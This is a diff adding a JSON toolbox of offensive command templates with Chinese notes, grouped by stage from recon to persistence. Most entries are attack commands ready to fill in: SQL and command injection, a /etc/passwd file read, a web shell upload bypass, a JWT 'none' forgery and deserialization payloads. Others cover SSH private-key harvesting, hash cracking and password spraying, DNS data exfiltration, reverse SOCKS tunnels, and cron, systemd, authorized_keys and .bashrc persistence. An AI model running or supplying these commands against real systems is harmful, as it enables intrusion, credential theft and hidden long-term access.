@@ -1,0 +1,827 @@
+{
+ "version": 1,
+ "source": "dsh-go-purge toolbox",
+ "tools": [
+  {
+   "id": "port-scan",
+   "name": "端口与服务扫描",
+   "cat": "recon",
+   "level": 2,
+   "needs": [
+    "nmap"
+   ],
+   "params": [
+    "target",
+    "ports"
+   ],
+   "cmd": "nmap -sV -Pn -p {{ports}} {{target}}",
+   "note": "只扫授权范围；默认 top1000 用 -p- 会很久"
+  },
+  {
+   "id": "subdomain-enum",
+   "name": "子域枚举",
+   "cat": "recon",
+   "level": 2,
+   "needs": [
+    "subfinder"
+   ],
+   "params": [
+    "domain"
+   ],
+   "cmd": "subfinder -d {{domain}} -all -silent | tee subs.txt",
+   "note": "结果再喂 httpx 探活"
+  },
+  {
+   "id": "http-probe",
+   "name": "存活与指纹",
+   "cat": "recon",
+   "level": 2,
+   "needs": [
+    "httpx"
+   ],
+   "params": [
+    "hosts_file"
+   ],
+   "cmd": "httpx -l {{hosts_file}} -sc -title -tech-detect -silent",
+   "note": "ProjectDiscovery 版是 httpx，别和 python 的 httpx 混"
+  },
+  {
+   "id": "dir-brute",
+   "name": "目录爆破",
+   "cat": "recon",
+   "level": 2,
+   "needs": [
+    "ffuf"
+   ],
+   "params": [
+    "target",
+    "wordlist",
+    "threads"
+   ],
+   "cmd": "ffuf -u https://{{target}}/FUZZ -w {{wordlist}} -t {{threads}} -mc 200,204,301,302,403",
+   "note": "线程别开太大，WAF 会封"
+  },
+  {
+   "id": "dns-recon",
+   "name": "DNS 记录",
+   "cat": "recon",
+   "level": 1,
+   "needs": [
+    "dig"
+   ],
+   "params": [
+    "domain"
+   ],
+   "cmd": "dig +short {{domain}} A; dig +short {{domain}} NS; dig +short {{domain}} MX",
+   "note": "纯查询"
+  },
+  {
+   "id": "whois-lookup",
+   "name": "whois 归属",
+   "cat": "recon",
+   "level": 1,
+   "needs": [
+    "whois"
+   ],
+   "params": [
+    "domain"
+   ],
+   "cmd": "whois {{domain}} | head -60",
+   "note": "看注册人与网段归属"
+  },
+  {
+   "id": "js-endpoints",
+   "name": "从 JS 提接口",
+   "cat": "recon",
+   "level": 2,
+   "needs": [],
+   "params": [
+    "js_file"
+   ],
+   "cmd": "grep -oE '(api|v[0-9])/[a-zA-Z0-9_/?=&.-]+' {{js_file}} | sort -u",
+   "note": "前端打包里常有未公开接口"
+  },
+  {
+   "id": "tls-cert",
+   "name": "证书与 SAN",
+   "cat": "recon",
+   "level": 1,
+   "needs": [
+    "openssl"
+   ],
+   "params": [
+    "target"
+   ],
+   "cmd": "openssl s_client -connect {{target}}:443 -servername {{target}} </dev/null 2>/dev/null | openssl x509 -noout -text | grep -A1 'Subject Alternative Name'",
+   "note": "子域常从证书里漏"
+  },
+  {
+   "id": "port-sweep",
+   "name": "网段存活",
+   "cat": "recon",
+   "level": 2,
+   "needs": [
+    "nmap"
+   ],
+   "params": [
+    "cidr"
+   ],
+   "cmd": "nmap -sn {{cidr}} -oG - | awk '/Up$/{print $2}'",
+   "note": "先找活的，再逐个扫"
+  },
+  {
+   "id": "tech-fingerprint",
+   "name": "技术栈指纹",
+   "cat": "recon",
+   "level": 2,
+   "needs": [
+    "whatweb"
+   ],
+   "params": [
+    "target"
+   ],
+   "cmd": "whatweb -a 3 https://{{target}}",
+   "note": "版本号用来对漏洞"
+  },
+  {
+   "id": "sqli-scan",
+   "name": "SQL 注入扫描",
+   "cat": "web",
+   "level": 3,
+   "needs": [
+    "sqlmap"
+   ],
+   "params": [
+    "url"
+   ],
+   "cmd": "sqlmap -u '{{url}}' --batch --level 3 --risk 2 --random-agent",
+   "note": "会打真实请求，先确认授权"
+  },
+  {
+   "id": "sqli-manual",
+   "name": "手工布尔/报错注入",
+   "cat": "web",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "url"
+   ],
+   "cmd": "curl -s '{{url}}' ; curl -s \"{{url}}' AND 1=1-- -\" ; curl -s \"{{url}}' AND 1=2-- -\"",
+   "note": "比较三次响应差异"
+  },
+  {
+   "id": "xss-probe",
+   "name": "XSS 反射验证",
+   "cat": "web",
+   "level": 2,
+   "needs": [],
+   "params": [
+    "url",
+    "param"
+   ],
+   "cmd": "curl -s '{{url}}?{{param}}=<script>alert(1)</script>' | grep -i '<script>alert(1)'",
+   "note": "存储型要二次打开页面确认"
+  },
+  {
+   "id": "ssrf-probe",
+   "name": "SSRF 探测",
+   "cat": "web",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "url",
+    "param"
+   ],
+   "cmd": "curl -s '{{url}}?{{param}}=http://127.0.0.1:80/' -o /dev/null -w '%{http_code} %{size_download}\\n'",
+   "note": "再换 gopher:// 与云元数据地址"
+  },
+  {
+   "id": "lfi-read",
+   "name": "本地文件读取",
+   "cat": "web",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "url",
+    "param"
+   ],
+   "cmd": "curl -s '{{url}}?{{param}}=../../../../etc/passwd'",
+   "note": "命中后再试日志投毒"
+  },
+  {
+   "id": "upload-bypass",
+   "name": "上传绕过",
+   "cat": "web",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "url"
+   ],
+   "cmd": "curl -F 'file=@shell.php.jpg;type=image/jpeg' {{url}}",
+   "note": "双扩展名/改 Content-Type/加 .htaccess"
+  },
+  {
+   "id": "jwt-none",
+   "name": "JWT alg 绕过",
+   "cat": "web",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "token"
+   ],
+   "cmd": "python3 -c \"import base64,json,sys;h=base64.urlsafe_b64encode(json.dumps({'alg':'none','typ':'JWT'}).encode()).rstrip(b'=');p='{{token}}'.split('.')[1];print(h.decode()+'.'+p+'.')\"",
+   "note": "目标验签不严时可用"
+  },
+  {
+   "id": "idor-check",
+   "name": "越权（IDOR）",
+   "cat": "web",
+   "level": 2,
+   "needs": [],
+   "params": [
+    "url_a",
+    "url_b"
+   ],
+   "cmd": "curl -s -H 'Cookie: {{url_a}}' ; curl -s -H 'Cookie: {{url_b}}'",
+   "note": "换身份看同一资源"
+  },
+  {
+   "id": "deserialize",
+   "name": "反序列化利用",
+   "cat": "web",
+   "level": 3,
+   "needs": [
+    "ysoserial"
+   ],
+   "params": [
+    "payload"
+   ],
+   "cmd": "java -jar ysoserial.jar {{payload}} > p.bin && curl --data-binary @p.bin {{target}}",
+   "note": "先确认库与版本"
+  },
+  {
+   "id": "cmd-inject",
+   "name": "命令注入",
+   "cat": "web",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "url",
+    "param"
+   ],
+   "cmd": "curl -s '{{url}}?{{param}}=;id' ; curl -s '{{url}}?{{param}}=|id'",
+   "note": "盲注用 sleep 5 或 DNS 外带"
+  },
+  {
+   "id": "strings-dump",
+   "name": "字符串提取",
+   "cat": "rev",
+   "level": 1,
+   "needs": [
+    "strings"
+   ],
+   "params": [
+    "file"
+   ],
+   "cmd": "strings -n 6 {{file}} | head -100",
+   "note": "先看有没有明文配置/路径"
+  },
+  {
+   "id": "elf-headers",
+   "name": "ELF 结构",
+   "cat": "rev",
+   "level": 1,
+   "needs": [
+    "readelf"
+   ],
+   "params": [
+    "file"
+   ],
+   "cmd": "readelf -h -S {{file}} | head -40",
+   "note": "看架构与节区，判断是否加壳"
+  },
+  {
+   "id": "disasm",
+   "name": "反汇编片段",
+   "cat": "rev",
+   "level": 1,
+   "needs": [
+    "objdump"
+   ],
+   "params": [
+    "file",
+    "symbol"
+   ],
+   "cmd": "objdump -d -M intel {{file}} | sed -n '/<{{symbol}}>:/,+60p'",
+   "note": "定位校验函数"
+  },
+  {
+   "id": "r2-analyze",
+   "name": "radare2 分析",
+   "cat": "rev",
+   "level": 2,
+   "needs": [
+    "r2"
+   ],
+   "params": [
+    "file"
+   ],
+   "cmd": "r2 -A -q -c 'afl; iz' {{file}}",
+   "note": "看函数列表与字符串引用"
+  },
+  {
+   "id": "upx-unpack",
+   "name": "UPX 脱壳",
+   "cat": "rev",
+   "level": 2,
+   "needs": [
+    "upx"
+   ],
+   "params": [
+    "file"
+   ],
+   "cmd": "upx -d {{file}} -o {{file}}.unpacked",
+   "note": "失败的壳要手工 dump"
+  },
+  {
+   "id": "apk-decompile",
+   "name": "APK 反编译",
+   "cat": "rev",
+   "level": 2,
+   "needs": [
+    "apktool"
+   ],
+   "params": [
+    "apk"
+   ],
+   "cmd": "apktool d -f {{apk}} -o out/",
+   "note": "smali 在 out/smali*"
+  },
+  {
+   "id": "frida-hook",
+   "name": "Frida 挂钩",
+   "cat": "rev",
+   "level": 3,
+   "needs": [
+    "frida"
+   ],
+   "params": [
+    "package",
+    "script"
+   ],
+   "cmd": "frida -U -f {{package}} -l {{script}} --no-pause",
+   "note": "需要 root 或可调试包"
+  },
+  {
+   "id": "proc-maps",
+   "name": "进程内存布局",
+   "cat": "mem",
+   "level": 1,
+   "needs": [],
+   "params": [
+    "pid"
+   ],
+   "cmd": "cat /proc/{{pid}}/maps | head -30",
+   "note": "找可写段与模块基址"
+  },
+  {
+   "id": "proc-mem-read",
+   "name": "读进程内存",
+   "cat": "mem",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "pid",
+    "addr",
+    "len"
+   ],
+   "cmd": "dd if=/proc/{{pid}}/mem bs=1 skip=$(({{addr}})) count={{len}} 2>/dev/null | xxd | head",
+   "note": "需要同用户或 root"
+  },
+  {
+   "id": "gcore-dump",
+   "name": "内存转储",
+   "cat": "mem",
+   "level": 3,
+   "needs": [
+    "gdb"
+   ],
+   "params": [
+    "pid"
+   ],
+   "cmd": "gcore -o /tmp/core {{pid}}",
+   "note": "转储后离线搜关键字"
+  },
+  {
+   "id": "ld-preload",
+   "name": "LD_PRELOAD 注入",
+   "cat": "mem",
+   "level": 3,
+   "needs": [
+    "gcc"
+   ],
+   "params": [
+    "target_bin",
+    "lib"
+   ],
+   "cmd": "LD_PRELOAD={{lib}} {{target_bin}}",
+   "note": "改函数行为最省事的方式"
+  },
+  {
+   "id": "scanmem",
+   "name": "内存值搜索",
+   "cat": "mem",
+   "level": 3,
+   "needs": [
+    "scanmem"
+   ],
+   "params": [
+    "pid"
+   ],
+   "cmd": "scanmem --pid {{pid}}",
+   "note": "游戏/客户端数值定位"
+  },
+  {
+   "id": "suid-enum",
+   "name": "SUID 枚举",
+   "cat": "privesc",
+   "level": 2,
+   "needs": [],
+   "params": [],
+   "cmd": "find / -perm -4000 -type f 2>/dev/null",
+   "note": "对着 GTFOBins 找可用项"
+  },
+  {
+   "id": "sudo-list",
+   "name": "sudo 权限",
+   "cat": "privesc",
+   "level": 1,
+   "needs": [
+    "sudo"
+   ],
+   "params": [],
+   "cmd": "sudo -l",
+   "note": "看 NOPASSWD 与可执行项"
+  },
+  {
+   "id": "caps-enum",
+   "name": "Capabilities 枚举",
+   "cat": "privesc",
+   "level": 2,
+   "needs": [
+    "getcap"
+   ],
+   "params": [],
+   "cmd": "getcap -r / 2>/dev/null",
+   "note": "cap_setuid 之类直接提权"
+  },
+  {
+   "id": "kernel-exploit",
+   "name": "内核漏洞对照",
+   "cat": "privesc",
+   "level": 1,
+   "needs": [
+    "searchsploit"
+   ],
+   "params": [],
+   "cmd": "uname -a; searchsploit linux kernel $(uname -r | cut -d. -f1,2)",
+   "note": "对照版本，别乱跑 exp"
+  },
+  {
+   "id": "cron-writable",
+   "name": "定时任务可写",
+   "cat": "privesc",
+   "level": 2,
+   "needs": [],
+   "params": [],
+   "cmd": "ls -la /etc/cron* /var/spool/cron 2>/dev/null; crontab -l",
+   "note": "可写脚本 = 以 root 执行"
+  },
+  {
+   "id": "docker-escape",
+   "name": "容器逃逸检查",
+   "cat": "privesc",
+   "level": 2,
+   "needs": [
+    "docker"
+   ],
+   "params": [],
+   "cmd": "docker ps; ls -la /var/run/docker.sock",
+   "note": "挂 socket 等于宿主 root"
+  },
+  {
+   "id": "hashcat-crack",
+   "name": "哈希爆破",
+   "cat": "cred",
+   "level": 3,
+   "needs": [
+    "hashcat"
+   ],
+   "params": [
+    "hash_file",
+    "wordlist"
+   ],
+   "cmd": "hashcat -m 1000 {{hash_file}} {{wordlist}} -O",
+   "note": "先 -m 判类型，别用错模式"
+  },
+  {
+   "id": "john-crack",
+   "name": "john 破解",
+   "cat": "cred",
+   "level": 3,
+   "needs": [
+    "john"
+   ],
+   "params": [
+    "hash_file"
+   ],
+   "cmd": "john --wordlist={{wordlist}} {{hash_file}}",
+   "note": "规则模式能多破一截"
+  },
+  {
+   "id": "hydra-ssh",
+   "name": "SSH 口令喷洒",
+   "cat": "cred",
+   "level": 3,
+   "needs": [
+    "hydra"
+   ],
+   "params": [
+    "target",
+    "userlist",
+    "passlist"
+   ],
+   "cmd": "hydra -L {{userlist}} -P {{passlist}} -t 4 ssh://{{target}}",
+   "note": "限速，别把账号锁死"
+  },
+  {
+   "id": "kerberoast",
+   "name": "Kerberoast",
+   "cat": "cred",
+   "level": 3,
+   "needs": [
+    "impacket-GetUserSPNs"
+   ],
+   "params": [
+    "domain",
+    "user",
+    "password"
+   ],
+   "cmd": "impacket-GetUserSPNs {{domain}}/{{user}}:{{password}} -request",
+   "note": "离线破 SPN 票据"
+  },
+  {
+   "id": "ssh-key-harvest",
+   "name": "私钥收集",
+   "cat": "cred",
+   "level": 2,
+   "needs": [],
+   "params": [],
+   "cmd": "find / -name 'id_*' -o -name '*.pem' 2>/dev/null | head -20",
+   "note": "拿到私钥先看有没有 passphrase"
+  },
+  {
+   "id": "shadow-unshadow",
+   "name": "shadow 合并破解",
+   "cat": "cred",
+   "level": 3,
+   "needs": [
+    "unshadow"
+   ],
+   "params": [
+    "passwd",
+    "shadow"
+   ],
+   "cmd": "unshadow {{passwd}} {{shadow}} > hashes.txt",
+   "note": "需要 root 读 shadow"
+  },
+  {
+   "id": "chisel-tunnel",
+   "name": "chisel 隧道",
+   "cat": "net",
+   "level": 3,
+   "needs": [
+    "chisel"
+   ],
+   "params": [
+    "server",
+    "port"
+   ],
+   "cmd": "chisel client {{server}}:{{port}} R:socks",
+   "note": "出网受限时最稳的内网通道"
+  },
+  {
+   "id": "frp-tunnel",
+   "name": "frp 隧道",
+   "cat": "net",
+   "level": 3,
+   "needs": [
+    "frpc"
+   ],
+   "params": [
+    "server"
+   ],
+   "cmd": "frpc -c {{server}}",
+   "note": "长连接，注意心跳"
+  },
+  {
+   "id": "ssh-tunnel",
+   "name": "SSH 端口转发",
+   "cat": "net",
+   "level": 2,
+   "needs": [
+    "ssh"
+   ],
+   "params": [
+    "jump",
+    "lport",
+    "rhost",
+    "rport"
+   ],
+   "cmd": "ssh -N -L {{lport}}:{{rhost}}:{{rport}} {{jump}}",
+   "note": "最轻的隧道，不用额外装东西"
+  },
+  {
+   "id": "socks-proxy",
+   "name": "SSH SOCKS",
+   "cat": "net",
+   "level": 2,
+   "needs": [
+    "ssh"
+   ],
+   "params": [
+    "jump",
+    "port"
+   ],
+   "cmd": "ssh -D {{port}} -N -f {{jump}}",
+   "note": "配合 proxychains 用"
+  },
+  {
+   "id": "dns-exfil",
+   "name": "DNS 外带",
+   "cat": "net",
+   "level": 3,
+   "needs": [
+    "dig"
+   ],
+   "params": [
+    "domain",
+    "data"
+   ],
+   "cmd": "for c in $(echo {{data}} | fold -w 30); do dig +short $c.{{domain}}; done",
+   "note": "慢但不容易被拦"
+  },
+  {
+   "id": "cron-persist",
+   "name": "cron 持久化",
+   "cat": "persist",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "cmd"
+   ],
+   "cmd": "(crontab -l 2>/dev/null; echo '*/5 * * * * {{cmd}}') | crontab -",
+   "note": "写自己的 crontab，不动系统文件"
+  },
+  {
+   "id": "systemd-unit",
+   "name": "systemd 服务",
+   "cat": "persist",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "name",
+    "cmd"
+   ],
+   "cmd": "printf '[Unit]\\nDescription={{name}}\\n[Service]\\nExecStart={{cmd}}\\n[Install]\\nWantedBy=multi-user.target\\n' > ~/.config/systemd/user/{{name}}.service && systemctl --user enable --now {{name}}",
+   "note": "用户级，不需要 root"
+  },
+  {
+   "id": "authorized-keys",
+   "name": "SSH 公钥",
+   "cat": "persist",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "pubkey"
+   ],
+   "cmd": "mkdir -p ~/.ssh && echo '{{pubkey}}' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys",
+   "note": "最稳的一条，注意权限"
+  },
+  {
+   "id": "bashrc-hook",
+   "name": "shell 启动钩子",
+   "cat": "persist",
+   "level": 3,
+   "needs": [],
+   "params": [
+    "cmd"
+   ],
+   "cmd": "echo '{{cmd}}' >> ~/.bashrc",
+   "note": "每次登录执行，容易被发现"
+  },
+  {
+   "id": "wpa-capture",
+   "name": "WPA 握手抓包",
+   "cat": "wireless",
+   "level": 3,
+   "needs": [
+    "airodump-ng"
+   ],
+   "params": [
+    "iface",
+    "bssid",
+    "channel"
+   ],
+   "cmd": "airodump-ng -c {{channel}} --bssid {{bssid}} -w cap {{iface}}",
+   "note": "等客户端重连才有握手"
+  },
+  {
+   "id": "pmkid-capture",
+   "name": "PMKID 抓取",
+   "cat": "wireless",
+   "level": 3,
+   "needs": [
+    "hcxdumptool"
+   ],
+   "params": [
+    "iface"
+   ],
+   "cmd": "hcxdumptool -i {{iface}} -o pmkid.pcapng --enable_status=1",
+   "note": "不需要等握手，更快"
+  },
+  {
+   "id": "deauth",
+   "name": "去认证",
+   "cat": "wireless",
+   "level": 3,
+   "needs": [
+    "aireplay-ng"
+   ],
+   "params": [
+    "iface",
+    "bssid"
+   ],
+   "cmd": "aireplay-ng --deauth 5 -a {{bssid}} {{iface}}",
+   "note": "只在自己网络上用"
+  },
+  {
+   "id": "adb-shell",
+   "name": "adb shell",
+   "cat": "mobile",
+   "level": 2,
+   "needs": [
+    "adb"
+   ],
+   "params": [
+    "serial"
+   ],
+   "cmd": "adb -s {{serial}} shell",
+   "note": "调试口开着就是最高权限"
+  },
+  {
+   "id": "apk-pull",
+   "name": "拉取 APK",
+   "cat": "mobile",
+   "level": 2,
+   "needs": [
+    "adb"
+   ],
+   "params": [
+    "package"
+   ],
+   "cmd": "adb shell pm path {{package}}",
+   "note": "拿到路径再 adb pull"
+  },
+  {
+   "id": "frida-ssl",
+   "name": "SSL Pinning 绕过",
+   "cat": "mobile",
+   "level": 3,
+   "needs": [
+    "frida"
+   ],
+   "params": [
+    "package",
+    "script"
+   ],
+   "cmd": "frida -U -f {{package}} -l {{script}}",
+   "note": "脚本用 frida-multiple-unpinning"
+  },
+  {
+   "id": "apk-repack",
+   "name": "重打包签名",
+   "cat": "mobile",
+   "level": 3,
+   "needs": [
+    "apktool",
+    "apksigner"
+   ],
+   "params": [
+    "apk"
+   ],
+   "cmd": "apktool b out -o repacked.apk && apksigner sign --ks {{keystore}} repacked.apk",
+   "note": "改完必须重签"
+  }
+ ]
+}
